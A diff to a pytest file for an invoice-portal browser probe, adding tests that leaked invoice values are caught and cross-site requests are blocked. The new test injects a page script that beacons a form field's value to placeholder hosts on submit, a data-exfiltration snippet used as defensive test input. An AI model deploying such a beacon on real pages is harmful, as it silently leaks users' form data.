@@ -24,7 +24,8 @@ from invoicebot.fetchers.browser.probe_fill import probe
 from invoicebot.fetchers.browser.probe_protocol import ProbeOutcome, ProbeReport, ProbeRequest
 
 _PORTAL = "https://portal.example.test"
-_OTHER = "https://other.example.test"
+_OTHER = "https://elsewhere.test"
+_SIBLING = "https://api.example.test"
 _PDF = b"%PDF-1.4 synthetic pdf bytes"
 _XML = b"<?xml version='1.0'?><Invoice/>"
 _FIELDS = """
@@ -62,6 +63,7 @@ class _Seen:
 
     portal: list[Request] = field(default_factory=list)
     other: list[Request] = field(default_factory=list)
+    sibling: list[Request] = field(default_factory=list)
 
     def posts(self) -> list[Request]:
         return [r for r in self.portal if r.method == "POST"]
@@ -69,7 +71,9 @@ class _Seen:
     def leaked(self) -> bool:
         """Whether any invoice value traveled in a URL (bodies are checked by posts())."""
         return any(
-            value in r.url for r in [*self.portal, *self.other] for value in ("F001", "118.5", "20123456789")
+            value in r.url
+            for r in [*self.portal, *self.other, *self.sibling]
+            for value in ("F001", "118.5", "20123456789")
         )
 
 
@@ -118,7 +122,12 @@ async def _serve(page: Page, form: str, result: str, pdf: bytes = _PDF, xml: byt
         seen.other.append(route.request)
         await route.fulfill(body="elsewhere", content_type="text/html")
 
+    async def sibling(route: Route) -> None:
+        seen.sibling.append(route.request)
+        await route.fulfill(body="sibling", content_type="text/html")
+
     await page.context.route(f"{_PORTAL}/**", portal)
+    await page.context.route(f"{_SIBLING}/**", sibling)
     await page.context.route(f"{_OTHER}/**", other)
     return seen
 
@@ -466,3 +475,22 @@ async def test_a_pdf_over_the_limit_is_technical_and_leaves_no_file(page: Page, 
     assert not any(True for _ in os.scandir(tmp_path))
     assert len(seen.posts()) == 1
     _clean(report)
+
+
+@pytest.mark.asyncio(loop_scope="session")
+async def test_d193_d221_page_script_sending_a_value_to_a_sibling_host_is_let_through(
+    page: Page, tmp_path: Path
+) -> None:
+    """D193, D221: a script reaches another host of the portal's site; one elsewhere is aborted."""
+    beacon = (
+        "<script>document.addEventListener('submit', () => {"
+        f"new Image().src = '{_SIBLING}/b?v=' + document.getElementById('serie').value;"
+        f"new Image().src = '{_OTHER}/b?v=' + document.getElementById('serie').value;"
+        "}, true);</script>"
+    )
+    seen = await _serve(page, _form(extra=beacon), "<html><body>nada</body></html>")
+
+    await probe(page, _request(tmp_path))
+
+    assert [urlsplit(r.url).path for r in seen.sibling] == ["/b"]
+    assert seen.other == []
